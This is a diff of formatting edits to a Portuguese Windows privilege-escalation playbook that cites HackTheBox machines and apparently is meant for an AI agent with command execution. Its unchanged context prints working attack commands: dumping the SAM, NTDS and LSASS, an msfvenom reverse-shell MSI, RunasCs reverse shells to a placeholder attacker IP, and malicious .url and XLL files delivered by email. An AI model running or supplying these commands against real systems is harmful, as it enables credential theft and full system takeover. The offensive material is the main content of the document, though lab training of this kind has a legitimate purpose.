@@ -27,6 +27,7 @@ hostname
 Use `execute_command` para `whoami /priv` e identificar:
 
 ### SeImpersonatePrivilege / SeAssignPrimaryTokenPrivilege → SYSTEM garantido
+
 ```powershell
 # GodPotato (Windows 10/11 + Server 2012-2022)
 .\GodPotato-NET4.exe -cmd "cmd /c whoami"
@@ -46,7 +47,7 @@ Import-Module NtObjectManager
 $token = Get-NtToken -Duplicate -TokenType Primary
 ```
 
-### SeManageVolumePrivilege (HTB DarkZero):
+### SeManageVolumePrivilege (HTB DarkZero)
 
 ```powershell
 # SeManageVolumeExploit — modifica ACL de volumes
@@ -56,6 +57,7 @@ $token = Get-NtToken -Duplicate -TokenType Primary
 ```
 
 ### SeBackupPrivilege (HTB Rebound, Freelancer)
+
 ```powershell
 # Dump de registry hives (sem VSS)
 reg save HKLM\SAM C:\Temp\SAM
@@ -80,6 +82,7 @@ secretsdump.py -ntds ntds.dit -system SYSTEM LOCAL
 ```
 
 ### SeDebugPrivilege
+
 ```powershell
 # Dump do LSASS via ProcDump
 .\procdump.exe -accepteula -ma lsass.exe C:\Temp\lsass.dmp
@@ -137,13 +140,14 @@ reg query HKLM\SYSTEM\CurrentControlSet\Services\VulnService
 ## Passo 4 — Grupos privilegiados
 
 ### Backup Operators
+
 ```powershell
 # Ver Passo 1 — SeBackupPrivilege
 # Ou usar wbadmin para backup do AD:
 wbadmin start backup -quiet -backuptarget:\\<KALI_IP>\share -include:c:\windows\ntds
 ```
 
-### GPO Managers (HTB Office):
+### GPO Managers (HTB Office)
 
 ```powershell
 # SharpGPOAbuse
@@ -152,6 +156,7 @@ gpupdate /force
 ```
 
 ### Print Operators
+
 ```powershell
 # Carregar driver malicioso (SeLoadDriverPrivilege via grupo)
 ```
@@ -202,10 +207,12 @@ reg query HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallEle
 reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
 # Se ambos = 0x1:
 ```
+
 ```bash
 # Kali: gerar MSI malicioso
 msfvenom -p windows/x64/shell_reverse_tcp LHOST=<KALI_IP> LPORT=4444 -f msi -o shell.msi
 ```
+
 ```powershell
 msiexec /quiet /qn /i C:\Temp\shell.msi
 ```
@@ -256,6 +263,7 @@ schtasks /query /fo LIST /v | findstr /i "pass\|user\|run as"
 ## Passo 10 — Técnicas de entrega de payload (Windows)
 
 ### RunasCs (execução como outro usuário)
+
 ```powershell
 # Executar como usuário diferente com credenciais
 .\RunasCs.exe username password cmd -r <KALI_IP>:<PORT>
@@ -265,7 +273,7 @@ schtasks /query /fo LIST /v | findstr /i "pass\|user\|run as"
 .\RunasCs.exe username password cmd --bypass-uac --logon-type 5 -r <KALI_IP>:<PORT>
 ```
 
-### Malicious Shortcut (.url/.lnk) — HTB Axlle, Mist:
+### Malicious Shortcut (.url/.lnk) — HTB Axlle, Mist
 
 ```bash
 # Criar .url malicioso no Kali
@@ -288,7 +296,7 @@ copy evil.url "C:\inetpub\testing\"
 copy evil.url "C:\Common Applications\"
 ```
 
-### Malicious XLL Excel Add-in (HTB Axlle):
+### Malicious XLL Excel Add-in (HTB Axlle)
 
 ```bash
 # No Kali: criar com msfvenom (simulação)
@@ -300,7 +308,7 @@ swaks --to target@domain.htb --from attacker@domain.htb \
   --attach invoice.xll --server <SMTP_IP>
 ```
 
-### StandaloneRunner LOLBIN (HTB Axlle):
+### StandaloneRunner LOLBIN (HTB Axlle)
 
 ```powershell
 # Roda como SYSTEM automaticamente
@@ -356,7 +364,7 @@ wmic qfe list brief
 ```
 
 | CVE | Afeta | Técnica |
-| -----|-------|---------|
+| ----- | ------- | --------- |
 | CVE-2021-1675 / CVE-2021-34527 | Print Spooler | PrintNightmare — DLL maliciosa como driver |
 | CVE-2021-36934 | Win10 1809+ HiveNightmare | `icacls C:\Windows\System32\config\SAM` → users podem ler |
 | CVE-2023-2640 + CVE-2023-32629 | Ubuntu WSL/VMs | GameOverlay (ver privesc-linux) |
